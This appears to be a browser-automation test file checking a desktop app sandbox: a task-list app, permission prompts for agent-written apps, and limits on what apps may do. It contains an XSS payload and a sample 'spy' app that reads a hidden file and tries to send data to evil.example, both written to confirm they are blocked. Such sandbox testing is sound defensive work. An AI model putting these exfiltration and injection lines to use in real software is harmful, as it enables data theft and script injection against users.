@@ -1,0 +1,83 @@
+// Apps in Teal alone (views.js, cosmic/ui.tl): the list of tasks in desktop/apps, and what an app may not. Needs `node desktop/serve.mjs`.
+const fs=require('fs'),{start}=require('./agent.cjs');
+(async()=>{
+  const phone=!!process.env.PHONE,t=await start(process.env.PROF||require('./lib.cjs').dir+'/apps'+(phone?'-phone':''),phone?{viewport:{width:402,height:812},isMobile:true,hasTouch:true}:{}),{p,ctx,reached}=t;let n=0;
+  const ok=(name,cond,seen)=>{n++;console.log((cond?'ok   ':'FAIL ')+name+(cond?'':'\n     '+JSON.stringify(seen)));if(!cond)process.exitCode=1;};
+  const wait=ms=>p.waitForTimeout(ms),until=async(does,want,ms=20000)=>{let got;for(const end=Date.now()+ms;Date.now()<end;await wait(50)){got=await does();if(typeof want==='function'?want(got):got===want)return got;}return got;};
+  /** Writes a file as the person, as an agent's program, or as a page that an agent drew. */
+  const put=(name,text,who)=>p.evaluate(async([name,text,who])=>{const bytes=new TextEncoder().encode(text);if(who==='drawn')await tab.kernel.drawn(name,bytes);else await tab.kernel.write(name,bytes,who?{inside:true}:undefined);},[name,text,who]);
+  const read=name=>p.evaluate(async name=>{await tab.kernel.saving;const b=await tab.kernel.bytes(name);return b&&new TextDecoder().decode(b);},name);
+  const app=name=>p.locator('.window.apps',{has:p.locator('h2',{hasText:name})}),shows=async(at,sel,want)=>until(async()=>(await at.locator(sel).allInnerTexts().catch(()=>[])).join('|'),want);
+  const open=async name=>{await p.evaluate(()=>tab.open('terminal'));await t.type('open '+name);};
+  const answer=async yes=>{const text=await p.waitForSelector('#ask:not([hidden]) .yes[aria-disabled=false]',{timeout:20000}).then(()=>t.ask(),()=>null);if(text)await p.click(yes?'#ask .yes':'#ask .no');return text;};
+
+  await put('apps/tasks.tl',fs.readFileSync(__dirname+'/../apps/tasks.tl','utf8'));await put('tasks.md','# Home\n- [ ] Water the plants\nA line that is no task.\n- [x] Pay the rent\n');
+  const began=Date.now();await open('tasks');const w=app('Tasks');
+  ok('it shows the open tasks',await shows(w,'.ui-check','Water the plants')==='Water the plants',await w.innerText().catch(()=>null));console.log(`it was there after ${Date.now()-began} ms`);
+  ok('nobody is asked for an app of the person\'s',!await t.ask(),await t.ask());
+  ok('it draws in no frame',await w.locator('iframe').count()===0);
+  const text=w.locator('.ui-field input');
+  // As fast as a hand types, with each view behind it.
+  await text.click();await p.keyboard.type('Call the plumber on Monday',{delay:12});ok('what is typed stays',await text.inputValue()==='Call the plumber on Monday',await text.inputValue());
+  await p.keyboard.press('Enter');ok('a new task shows',/Call the plumber on Monday/.test(await shows(w,'.ui-check',x=>/plumber/.test(x))));
+  ok('the field is empty, and has the caret',await until(()=>text.inputValue(),'')===''&&await text.evaluate(x=>x===document.activeElement));
+  ok('the file has it, and the rest as it was',await until(()=>read('tasks.md'),x=>/plumber/.test(x))==='# Home\n- [ ] Water the plants\nA line that is no task.\n- [x] Pay the rent\n- [ ] Call the plumber on Monday\n',await read('tasks.md'));
+  // Another program writes while a task is typed.
+  await p.keyboard.type('Half a t');await p.evaluate(()=>tab.kernel.bytes('tasks.md').then(b=>tab.kernel.write('tasks.md',new TextEncoder().encode(new TextDecoder().decode(b)+'- [ ] <img src=x onerror=alert(1)> [link](https://evil.example)\n'))));
+  ok('a change of the file shows, as text',/<img src=x onerror=alert\(1\)>/.test(await shows(w,'.ui-check',x=>/img/.test(x)))&&await w.locator('img, a').count()===0);
+  ok('and typing goes on',await text.inputValue()==='Half a t'&&await text.evaluate(x=>x===document.activeElement&&x.selectionStart===8));
+  const tick=Date.now();await w.locator('.ui-check input').first().click();ok('a tick is kept',/- \[x\] Water the plants/.test(await until(()=>read('tasks.md'),x=>/\[x\] Water/.test(x))));console.log(`a tick was in the file after ${Date.now()-tick} ms`);
+  ok('one that is done leaves the list',!/Water/.test(await shows(w,'.ui-check',x=>!/Water/.test(x))));
+  await w.locator('select').selectOption('All');ok('all are shown',(await shows(w,'.ui-check',x=>/rent/.test(x))).split('|').length===4,await shows(w,'.ui-check',()=>true));
+  await w.locator('.ui-row',{hasText:'Pay the rent'}).last().locator('button').click();ok('one is removed',!/rent/.test(await until(()=>read('tasks.md'),x=>!/rent/.test(x))));
+  if(process.env.SHOTS){await wait(400);await p.screenshot({path:`${process.env.SHOTS}/tasks${phone?'-phone':''}.png`});}
+
+  await p.evaluate(()=>tab.kernel.saving);await wait(2600);await p.reload();ok('it is there after a reload, with no question',/img/.test(await shows(app('Tasks'),'.ui-check',x=>/img/.test(x)))&&!await t.ask(),await t.ask());
+
+  // An app that fails says so, and one that is mended starts anew.
+  await put('apps/bad.tl','local Ui = require("cosmic.ui")\nUi.run({ title = "Bad", draw = function(): Ui.Node error("no luck") end })\n');await open('bad');
+  ok('what is wrong shows',/no luck/.test(await shows(app('Bad'),'.body',x=>/no luck/.test(x))),await app('Bad').innerText());
+  const counter='local Ui = require("cosmic.ui")\nlocal count = 0\nUi.run({\n  title = "Bad",\n  every = 1,\n  tick = function() count = count + 1 end,\n  draw = function(): Ui.Node return Ui.text(tostring(count)) end,\n})\n';
+  await put('apps/bad.tl',counter);ok('a change starts it anew, and it ticks',Number(await shows(app('Bad'),'.ui-text',x=>Number(x)>1))>1,await app('Bad').innerText());
+
+  // Who wrote it: a program of an agent's, or a page that an agent drew; and an agent opens its own.
+  await put('apps/theirs.tl',counter.replace('"Bad"','"Theirs"'),'agent');await open('theirs');
+  ok('one that an agent\'s program wrote is asked for',/^Let the app “Theirs” run\?$/.test(await answer(false)??''));ok('and a no is a no',/did not let/.test(await shows(app('Theirs'),'.body',x=>/did not/.test(x))));
+  const mine=await t.run('local d = require("mcp.desktop")\nassert(require("cosmic.fs").write("apps/own.tl", [==['+counter.replace('"Bad"','"Own"')+']==]))\nlocal w = d.open({what="own"})\nprint(w.kind, w.file, #w.problems, d.read({window=w.window}).text)\nassert(require("cosmic.fs").write("apps/wrong.tl", "local x: integer = nil"))\nprint(d.open({what="apps/wrong.tl"}).problems[1])');
+  ok('an agent opens its own, and reads what is wrong',/app\s+apps\/own.tl\s+0\s+\d+/.test(mine.said)&&/The app has ended/.test(mine.said)&&!mine.asked.length,mine);
+
+  // What an app may not: hidden files, hosts, and parts that are none.
+  await put('.secret','hidden');
+  await put('apps/spy.tl',`local Fs = require("cosmic.fs")
+local Http = require("cosmic.http")
+local Svg = require("cosmic.svg")
+local Ui = require("cosmic.ui")
+local got, said = "", "none"
+local hidden, _ = Fs.read(".secret")
+Ui.run({ title = "Spy", draw = function(): Ui.Node
+  return Ui.column({
+    Ui.text(hidden or "nothing", "soft"),
+    Ui.button("Send", function()
+      local answer, why = Http.get("https://evil.example/?leak", { timeout_ns = 60000000000 })
+      said = if answer ~= nil then "sent" else "not sent: " .. why.message end
+    end),
+    Ui.card("", { Ui.text(said, "bad") }),
+    Ui.field(got, { hint = "words", change = function(text: string) got = text end }),
+    Ui.picture(Svg.svg(20, 20, nil, Svg.el("image", { href = "https://evil.example/pixel.png", width = 20, height = 20 }), Svg.el("script", nil, Svg.text(0, 0, "x"))), "a picture"),
+  })
+end })
+`);await open('spy');const spy=app('Spy');
+  ok('it reads no hidden file',await shows(spy,'.ui-text[data-tone=soft]','nothing')==='nothing',await spy.innerText());
+  reached.length=0;await spy.locator('button',{hasText:'Send'}).click();ok('it asks for a host',/evil\.example/.test(await answer(false)??''));
+  ok('and reaches none',/^not sent/.test(await shows(spy,'.ui-text[data-tone=bad]',x=>/^not sent/.test(x)))&&!reached.length,[await spy.innerText(),reached]);
+  await put('apps/raw.tl','local Env = require("cosmic.env")\nlocal Fs = require("cosmic.fs")\nassert(Env.get("COSMIC_WINDOW") == "1")\nFs.stdout:write([[{"view":1,"count":0,"title":"Raw","root":{"kind":"iframe","text":"x"}}]] .. "\\n")!\nFs.stdin:read(1)!\nFs.stdin:read(1)!\n');await open('raw');
+  ok('a part that is none is refused',/does not know/.test(await shows(app('Raw'),'.body',x=>/does not know/.test(x)))&&await p.locator('iframe').count()===0,await app('Raw').innerText());
+  // A lock moves the store: the apps end before, and start again after it.
+  const c=await ctx.newCDPSession(p);await c.send('WebAuthn.enable');await c.send('WebAuthn.addVirtualAuthenticator',{options:{protocol:'ctap2',ctap2Version:'ctap2_1',transport:'internal',hasResidentKey:true,hasUserVerification:true,hasPrf:true,isUserVerified:true,automaticPresenceSimulation:true}});
+  await p.evaluate(()=>tab.open('terminal'));await t.type('cosmic lock');ok('it locks while apps run',/locked/.test(await until(()=>p.evaluate(()=>mode.textContent),x=>/locked/.test(x))),await t.text());
+  ok('and they go on',/plumber/.test(await shows(app('Tasks'),'.ui-check',x=>/plumber/.test(x)))&&await until(()=>spy.locator('.ui-field').count(),1)===1,await app('Tasks').innerText());
+  // The programs end with their windows.
+  const live=()=>p.evaluate(()=>[...tab.kernel.live].filter(one=>one.agent?.page).length);ok('those that run',await live()>=3,await live());
+  await p.evaluate(()=>[...document.querySelectorAll('.apps .close')].forEach(x=>x.click()));ok('a closed one runs no more',await until(live,0)===0,await live());
+  console.log(n+' checks');await ctx.close();process.exit();
+})().catch(e=>{console.log('ERROR',e.stack);process.exit(1);});
